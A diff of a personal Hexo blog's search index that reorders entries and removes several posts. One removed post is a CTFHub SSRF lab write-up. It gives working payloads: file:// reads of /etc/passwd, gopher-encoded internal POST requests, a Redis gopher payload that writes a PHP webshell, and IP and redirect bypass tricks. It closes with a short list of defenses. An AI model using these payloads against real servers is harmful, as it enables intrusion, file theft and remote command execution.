+<p>再pull,push就没问题了</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111828227.png"></p>
+<p>接下来就</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">hexo clean</span><br><span class="line">hexo g</span><br><span class="line">hexo d</span><br></pre></td></tr></table></figure>
+
+]]></content>
+      <categories>
+        <category>其他</category>
+      </categories>
+      <tags>
+        <tag>hexo报错</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>django·blog</title>
     <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
     <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
@@ -529,21 +687,6 @@
       </categories>
       <tags>
         <tag>django·blog</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>习思想</title>
-    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
-    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
-<blockquote>
-<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
-</blockquote>
-]]></content>
-      <categories>
-        <category>考公</category>
-      </categories>
-      <tags>
-        <tag>习思想</tag>
       </tags>
   </entry>
   <entry>
@@ -756,161 +899,18 @@
       </tags>
   </entry>
   <entry>
-    <title>ssrf-ctfhub</title>
-    <url>/2024/04/25/ssrf-ctfhub/</url>
-    <content><![CDATA[<h1 id="ssrf-ctfhub"><a href="#ssrf-ctfhub" class="headerlink" title="ssrf-ctfhub"></a>ssrf-ctfhub</h1><h2 id="什么是-SSRF"><a href="#什么是-SSRF" class="headerlink" title="什么是 SSRF?"></a>什么是 SSRF?</h2><p>攻击者从外网通过 SSRF 攻击访问到内网，接着对内网的应用展开攻击，这些应用包括但不限于 MySQL，redis，SMTP 等等 ……</p>
-<p>SSRF (全称：Server-Side Request Forgery:服务器端请求伪造) 是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。</p>
-<ul>
-<li>正是因为它是由服务端发起的，所以它能够请求到与它相连而与外网隔离的内部系统。</li>
-</ul>
-<h2 id="ssrf-漏洞产生原因"><a href="#ssrf-漏洞产生原因" class="headerlink" title="ssrf 漏洞产生原因"></a>ssrf 漏洞产生原因</h2><p>SSRF 形成的原因大都是由于服务端提供了从其他服务器应用获取数据的功能且没有对目标地址做过滤与限制。比如从指定 URL 地址获取网页文本内容，加载指定地址的图片，下载等等。</p>
-<p>由于一些危险函数与危险协议。我们以 PHP 为例，列举一下这些危险函数。</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file_get_contents()</span><br><span class="line">fsockopen()</span><br><span class="line">curl_exec()</span><br><span class="line">SoapClient</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>一些危险协议</li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file://</span><br><span class="line">gopher</span><br><span class="line">dict</span><br><span class="line"></span><br><span class="line">etc...</span><br></pre></td></tr></table></figure>
-
-<h2 id="ctfhub"><a href="#ctfhub" class="headerlink" title="ctfhub"></a>ctfhub</h2><h3 id="内网访问"><a href="#内网访问" class="headerlink" title="内网访问"></a>内网访问</h3><p>点击loadurl会出现一个url跳转，补充完整127.0.0.1&#x2F;flag.php即可得到flag</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=127.0.0.1/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240240545.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240245394.png"></p>
-<h3 id="伪协议读取"><a href="#伪协议读取" class="headerlink" title="伪协议读取"></a>伪协议读取</h3><p> <code>file伪协议</code>几乎是ssrf中最常用的伪协议 ,file:&#x2F;&#x2F; ,gopher ,dict, etc…</p>
-<p>提示是在web下，php  web默认是 &#x2F;var&#x2F;www&#x2F;html</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file:///var/www/html/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240241244.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240241087.png"></p>
-<h4 id="file"><a href="#file" class="headerlink" title="file:&#x2F;&#x2F;"></a>file:&#x2F;&#x2F;</h4><p>这种URL Schema可以尝试从文件系统中获取文件：</p>
-<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">http:<span class="regexp">//</span>example.com/ssrf.php?url=file:<span class="regexp">//</span><span class="regexp">/etc/pass</span>wd</span><br><span class="line">http:<span class="regexp">//</span>example.com/ssrf.php?url=file:<span class="regexp">//</span><span class="regexp">/C:/</span>Windows/win.ini</span><br></pre></td></tr></table></figure>
-
-<h3 id="端口扫描"><a href="#端口扫描" class="headerlink" title="端口扫描"></a>端口扫描</h3><p>8000-9000</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241233525.png"></p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">MySQL: 3306</span><br><span class="line">PostgreSQL: 5432</span><br><span class="line">FastCGI: 是由Web服务器（如Nginx或Apache）通过FastCGI协议与FastCGI进程通信。</span><br><span class="line">Redis: 6379</span><br><span class="line">SMTP (邮件服务): 25 (SMTP), 465 (SMTPS), 587 (submission) 是常见的SMTP端口，但具体使用哪个取决于配置。</span><br><span class="line">Zabbix: 10051 (Zabbix agent), 10052 (Zabbix server)</span><br><span class="line">Pymemcache: 由应用程序与Memcached服务器通信，通常使用默认的Memcached端口11211。</span><br><span class="line">Rbmemcache: 同样，Rbmemcache也是Memcached的Ruby客户端库，通常使用默认的Memcached端口11211。</span><br><span class="line">Phpmemcache: Phpmemcache是Memcached的PHP客户端库，同样通常使用默认的Memcached端口11211。</span><br><span class="line">Dmpmemcache: 我无法确定这个服务，但如果它也是Memcached的客户端库，那么它可能也使用默认的Memcached端口11211。</span><br></pre></td></tr></table></figure>
-
-
-
-<h3 id="POST请求"><a href="#POST请求" class="headerlink" title="POST请求"></a>POST请求</h3><p>访问： </p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=file:///var/www/html/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241232590.png"></p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">error_reporting</span>(<span class="number">0</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (<span class="variable">$_SERVER</span>[<span class="string">&quot;REMOTE_ADDR&quot;</span>] != <span class="string">&quot;127.0.0.1&quot;</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Just View From 127.0.0.1&quot;</span>;</span><br><span class="line">    <span class="keyword">return</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$flag</span>=<span class="title function_ invoke__">getenv</span>(<span class="string">&quot;CTFHUB&quot;</span>);</span><br><span class="line"><span class="variable">$key</span> = <span class="title function_ invoke__">md5</span>(<span class="variable">$flag</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&quot;key&quot;</span>]) &amp;&amp; <span class="variable">$_POST</span>[<span class="string">&quot;key&quot;</span>] == <span class="variable">$key</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="variable">$flag</span>;</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"></span><br><span class="line">&lt;form action=<span class="string">&quot;/flag.php&quot;</span> method=<span class="string">&quot;post&quot;</span>&gt;</span><br><span class="line">&lt;input type=<span class="string">&quot;text&quot;</span> name=<span class="string">&quot;key&quot;</span>&gt;</span><br><span class="line">&lt;!-- Debug: key=<span class="meta">&lt;?php</span> <span class="keyword">echo</span> <span class="variable">$key</span>;<span class="meta">?&gt;</span>--&gt;</span><br><span class="line">&lt;/form&gt;</span><br></pre></td></tr></table></figure>
-
-<p>得知：访问‘&#x2F;flag.php’路由可以获得key值，我们从127.0.0.1访问，key值对应就可以获得flag</p>
-<p>访问<code>?url=http://127.0.0.1/flag.php</code></p>
-<figure class="highlight html"><table><tr><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">action</span>=<span class="string">&quot;/flag.php&quot;</span> <span class="attr">method</span>=<span class="string">&quot;post&quot;</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;text&quot;</span> <span class="attr">name</span>=<span class="string">&quot;key&quot;</span>&gt;</span></span><br><span class="line"><span class="comment">&lt;!-- De<span class="doctag">bug:</span> key=51829de96f54bcc6e10e0d2ce29d4c7a--&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br></pre></td></tr></table></figure>
-
-<p>访问：</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=file:///var/www/html/index.php</span><br></pre></td></tr></table></figure>
-
-
-
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">error_reporting</span>(<span class="number">0</span>);</span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">header</span>(<span class="string">&quot;Help: here is 302.php&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (!<span class="keyword">isset</span>(<span class="variable">$_REQUEST</span>[<span class="string">&#x27;url&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: /?url=_&quot;</span>);</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$ch</span> = <span class="title function_ invoke__">curl_init</span>();</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_URL, <span class="variable">$_REQUEST</span>[<span class="string">&#x27;url&#x27;</span>]);</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_HEADER, <span class="number">0</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_FOLLOWLOCATION, <span class="number">1</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_exec</span>(<span class="variable">$ch</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_close</span>(<span class="variable">$ch</span>);</span><br><span class="line">&gt;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p>这里有可以利用的curl_exec ()， 根据题目说“ 会跟踪302跳转 ”</p>
+    <title>习思想</title>
+    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
+    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
 <blockquote>
-<p>302跳转的302是http状态码</p>
-<p>表示请求的网页自请求的网页移动到了新的位置，搜索引擎索引中保存原来的URL</p>
-<p>这里可以通过访问302.php，并且传参gopher来伪造本地访问</p>
+<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
 </blockquote>
-<p>访问<code>?url=http://127.0.0.1/302.php</code></p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;url&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: <span class="subst">&#123;$_GET[&#x27;url&#x27;]&#125;</span>&quot;</span>);</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br></pre></td></tr></table></figure>
-
-
-
-<h4 id="gopher"><a href="#gopher" class="headerlink" title="gopher:&#x2F;&#x2F;"></a>gopher:&#x2F;&#x2F;</h4><p>什么是gopher协议</p>
-<p><code>gopher</code>协议是一种信息查找系统，他将<code>Internet</code>上的文件组织成某种索引，方便用户从<code>Internet</code>的一处带到另一处。在<code>WWW</code>出现之前，<code>Gopher</code>是<code>Internet</code>上最主要的信息检索工具，Gopher站点也是最主要的站点，使用<code>tcp70</code>端口。利用此协议可以攻击内网的 Redis、Mysql、FastCGI、Ftp等等，也可以发送 GET、POST 请求。这拓宽了 SSRF 的攻击面。</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher协议的格式：gopher://ip:port/_METHOD /file HTTP/1.1 http-header&amp;body</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>gopher协议发送http get请求</li>
-</ul>
-<blockquote>
-<p>构造<code>HTTP</code>数据包</p>
-<p><code>URL</code>编码、替换回车换行为<code>%0d%0a</code>，<code>HTTP</code>包最后加<code>%0d%0a</code>代表消息结束</p>
-</blockquote>
-<ul>
-<li>gopher协议发送http post请求</li>
-</ul>
-<blockquote>
-<p><code>POST</code>与<code>GET</code>传参的区别：它有<code>4</code>个参数为必要参数</p>
-<p>需要传递<code>Content-Type</code>,<code>Content-Length</code>,<code>host</code>,<code>post</code>的参数</p>
-<p>然后构造<code>HTTP</code>数据包</p>
-<p><code>URL</code>编码、替换回车换行为<code>%0d%0a</code>，<code>HTTP</code>包最后加<code>%0d%0a</code>代表消息结束</p>
-</blockquote>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher%3A//127.0.0.1%3A80/_POST%2520/flag.php%2520HTTP/1.1%250D%250AHost%253A%2520127.0.0.1%250D%250AContent-Type%253A%2520application/x-www-form-urlencoded%250D%250AContent-Length%253A%252036%250D%250A%250D%250Akey%253Da68a3b03e80ce7fef96007dfa01dc077%250D%250A</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241922075.png"></p>
-<h3 id="上传文件"><a href="#上传文件" class="headerlink" title="上传文件"></a>上传文件</h3><p>思路和上面一样，利用gopher协议。先抓一个上传文件的包：</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">POST /flag.php HTTP/1.1</span><br><span class="line">Host: 127.0.0.1</span><br><span class="line">Content-Length: 293</span><br><span class="line">Cache-Control: max-age=0</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">Origin: http://challenge-33d0956f0ecb092a.sandbox.ctfhub.com:10800/</span><br><span class="line">Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.190 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Referer: http://challenge-33d0956f0ecb092a.sandbox.ctfhub.com:10800/?url=http://127.0.0.1/flag.php</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9</span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;test.txt&quot;</span><br><span class="line">Content-Type: text/plain</span><br><span class="line"></span><br><span class="line">hello world!</span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">Content-Disposition: form-data; name=&quot;submit&quot;</span><br><span class="line"></span><br><span class="line">submit</span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or--</span><br></pre></td></tr></table></figure>
-
-<p>再改成gopher协议格式</p>
-<p>贴一个别人写的<a href="https://www.freebuf.com/articles/web/265646.html">脚本</a>：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> urllib.parse</span><br><span class="line"></span><br><span class="line">payload = \</span><br><span class="line"><span class="string">&quot;&quot;&quot;POST /flag.php HTTP/1.1</span></span><br><span class="line"><span class="string">Host: 127.0.0.1</span></span><br><span class="line"><span class="string">Content-Length: 293</span></span><br><span class="line"><span class="string">Cache-Control: max-age=0</span></span><br><span class="line"><span class="string">Upgrade-Insecure-Requests: 1</span></span><br><span class="line"><span class="string">Origin: http://challenge-a09b30b9de9fb026.sandbox.ctfhub.com:10080</span></span><br><span class="line"><span class="string">Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryz0BDuCoolR1Vg7or</span></span><br><span class="line"><span class="string">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.190 Safari/537.36</span></span><br><span class="line"><span class="string">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span></span><br><span class="line"><span class="string">Referer: http://challenge-a09b30b9de9fb026.sandbox.ctfhub.com:10080/?url=http://127.0.0.1/flag.php</span></span><br><span class="line"><span class="string">Accept-Encoding: gzip, deflate</span></span><br><span class="line"><span class="string">Accept-Language: zh-CN,zh;q=0.9</span></span><br><span class="line"><span class="string">Connection: close</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span></span><br><span class="line"><span class="string">Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;test.txt&quot;</span></span><br><span class="line"><span class="string">Content-Type: text/plain</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">hello world!</span></span><br><span class="line"><span class="string">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span></span><br><span class="line"><span class="string">Content-Disposition: form-data; name=&quot;submit&quot;</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">submit</span></span><br><span class="line"><span class="string">------WebKitFormBoundaryz0BDuCoolR1Vg7or--</span></span><br><span class="line"><span class="string">&quot;&quot;&quot;</span></span><br><span class="line">tmp = urllib.parse.quote(payload)</span><br><span class="line">new = tmp.replace(<span class="string">&#x27;%0A&#x27;</span>,<span class="string">&#x27;%0D%0A&#x27;</span>)</span><br><span class="line">result = <span class="string">&#x27;gopher://127.0.0.1:80/&#x27;</span>+<span class="string">&#x27;_&#x27;</span>+new</span><br><span class="line">result = urllib.parse.quote(result)</span><br><span class="line"><span class="built_in">print</span>(result)</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404242112284.png"></p>
-<h3 id="FastCGI协议"><a href="#FastCGI协议" class="headerlink" title="FastCGI协议 "></a>FastCGI协议 <a href="https://blog.csdn.net/mysteryflower/article/details/94386461"></a></h3><p>应用： <a href="https://so.csdn.net/so/search?q=nginx&spm=1001.2101.3001.7020">nginx</a>可以通过fastcgi来对接php </p>
-<p> PHP-FPM未授权访问漏洞：PHP-FPM默认监听9000端口，如果这个端口暴露在公网，则我们可以自己构造fastcgi协议，和fpm进行通信 </p>
-<p>利用<a href="https://codechina.csdn.net/mirrors/tarunkant/Gopherus/-/tree/master">Gopherus</a>.工具生成攻击FastCGI的payload </p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404242204376.png"></p>
-<p>上传：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404242203397.png"></p>
-<p>连接成功：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404242203519.png"></p>
-<blockquote>
-<p>因为是get传参，需要再原基础payload基础上在进行url编码</p>
-</blockquote>
-<h3 id="redis协议"><a href="#redis协议" class="headerlink" title="redis协议"></a>redis协议</h3><p> 主要利用redis未授权访问 </p>
-<p>还是利用<a href="https://codechina.csdn.net/mirrors/tarunkant/Gopherus/-/tree/master">Gopherus</a>工具生成payload,直接打，记得再次编码</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A3%0D%0A%243%0D%0Aset%0D%0A%241%0D%0A1%0D%0A%2434%0D%0A%0A%0A%3C%3Fphp%20system%28%24_GET%5B%27cmd%27%5D%29%3B%20%3F%3E%0A%0A%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%243%0D%0Adir%0D%0A%2413%0D%0A/var/www/html%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%2410%0D%0Adbfilename%0D%0A%249%0D%0Ashell.php%0D%0A%2A1%0D%0A%244%0D%0Asave%0D%0A%0A</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p>按理说这样再连接蚁剑可以了，不知道为什么没打通</p>
-<h3 id="URL-Bypass"><a href="#URL-Bypass" class="headerlink" title="URL Bypass"></a>URL Bypass</h3><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=http://notfound.ctfhub.com@127.0.0.1/flag.php</span><br></pre></td></tr></table></figure>
-
-<h3 id="数字IP-Bypass"><a href="#数字IP-Bypass" class="headerlink" title="数字IP Bypass"></a>数字IP Bypass</h3><ul>
-<li>可以改变ip地址进制</li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">十六进制整数格式 = 0xC0A80001</span><br><span class="line">十进制整数格式 = 3232235521</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>省略格式</li>
-</ul>
-<p> 例如<code>10.0.0.1</code>可以写成<code>10.1</code> </p>
-<p>IP地址：127.0.0.1可以改写为:</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">十六进制 = 0x7F000001</span><br><span class="line">十进制 = 2130706433</span><br></pre></td></tr></table></figure>
-
-<p>payload:</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=http://0x7F000001/flag.php</span><br></pre></td></tr></table></figure>
-
-<h3 id="302跳转-Bypass"><a href="#302跳转-Bypass" class="headerlink" title="302跳转 Bypass"></a>302跳转 Bypass</h3><p>十进制依旧可以绕过</p>
-<ul>
-<li>想考的知识点是：</li>
-</ul>
-<p>SSRF中请求可能会跟随302跳转 </p>
-<ul>
-<li>利用方式：</li>
-</ul>
-<p>我生成一个短链接（ <a href="https://tinyurl.com/vdt6acjr">https://tinyurl.com/vdt6acjr</a> ）进行上传，但内容依然是127.0.0.1&#x2F;flag.php</p>
-<h3 id="DNS重绑定-Bypass"><a href="#DNS重绑定-Bypass" class="headerlink" title="DNS重绑定 Bypass"></a>DNS重绑定 Bypass</h3><p>十进制依旧依旧可以绕过</p>
-<ul>
-<li>想考的知识点是：</li>
-</ul>
-<p>在 DNS记录的生存时间（TTL） 设置为零的情况下， Web服务器就不会对指定域名解析的IP进行缓存 。</p>
-<ul>
-<li>利用方式：</li>
-</ul>
-<p>攻击者在DNS服务器中，指定了一个域名，它绑定了两个IP，一个是<code>127.0.0.1</code>，另一个是正常的公网IP<code>118.123.100.70</code>。攻击者 多次重复相同的HTTP请求 ，访问到127.0.0.1</p>
-<h2 id="防御"><a href="#防御" class="headerlink" title="防御"></a>防御</h2><figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">Copy1.禁止跳转</span><br><span class="line"><span class="number">2</span>.过滤返回信息</span><br><span class="line"><span class="number">3</span>.禁用不需要的协议，仅仅允许http和https请求。可以防止类似于file:<span class="regexp">//</span>, gopher:<span class="regexp">//</span>, ftp:<span class="regexp">//</span> 等引起的问题</span><br><span class="line"><span class="number">4</span>.设置URL白名单或者限制内网IP（使用<span class="keyword">gethostbyname</span>()判断是否为内网IP）</span><br><span class="line"><span class="number">5</span>.限制请求的端口为http常用的端口，比如 <span class="number">80</span>、<span class="number">443</span>、<span class="number">8080</span>、<span class="number">8090</span></span><br><span class="line"><span class="number">6</span>.统一错误信息，避免用户可以根据错误信息来判断远端服务器的端口状态。</span><br></pre></td></tr></table></figure>
-
-<p><a href="https://www.freebuf.com/articles/web/265646.html">参考链接</a></p>
 ]]></content>
       <categories>
-        <category>网络安全</category>
+        <category>考公</category>
       </categories>
       <tags>
-        <tag>ssrf-ctfhub</tag>
+        <tag>习思想</tag>
       </tags>
   </entry>
   <entry>
@@ -936,24 +936,6 @@
       </tags>
   </entry>
   <entry>
-    <title>住宿登记辅助系统</title>
-    <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
-<p>用的idea，java mvc框架详情看项目</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112027910.png"></p>
-<p>可以根据类型，标签，日期进行搜索</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112029445.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112031418.png"></p>
-<p>项目地址：<a href="https://github.com/hanggerui88/hotel">https://github.com/hanggerui88/hotel</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>java</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>党史</title>
     <url>/2025/10/04/%E5%85%9A%E5%8F%B2/</url>
     <content><![CDATA[<h1 id="党史"><a href="#党史" class="headerlink" title="党史"></a>党史</h1><blockquote>
@@ -970,6 +952,18 @@
       </categories>
       <tags>
         <tag>党史</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>人生目标1.0</title>
+    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
+    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
+]]></content>
+      <categories>
+        <category>自我思考</category>
+      </categories>
+      <tags>
+        <tag>人生目标</tag>
       </tags>
   </entry>
   <entry>
@@ -1105,15 +1099,21 @@
       </tags>
   </entry>
   <entry>
-    <title>人生目标1.0</title>
-    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
-    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
+    <title>住宿登记辅助系统</title>
+    <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
+<p>用的idea，java mvc框架详情看项目</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112027910.png"></p>
+<p>可以根据类型，标签，日期进行搜索</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112029445.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112031418.png"></p>
+<p>项目地址：<a href="https://github.com/hanggerui88/hotel">https://github.com/hanggerui88/hotel</a></p>
 ]]></content>
       <categories>
-        <category>自我思考</category>
+        <category>课设</category>
       </categories>
       <tags>
-        <tag>人生目标</tag>
+        <tag>java</tag>
       </tags>
   </entry>
   <entry>
@@ -1197,35 +1197,6 @@
       </tags>
   </entry>
   <entry>
-    <title>强化大脑</title>
-    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
-    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
-<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
-</ul>
-<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
-<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
-<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
-</ul>
-<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
-<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
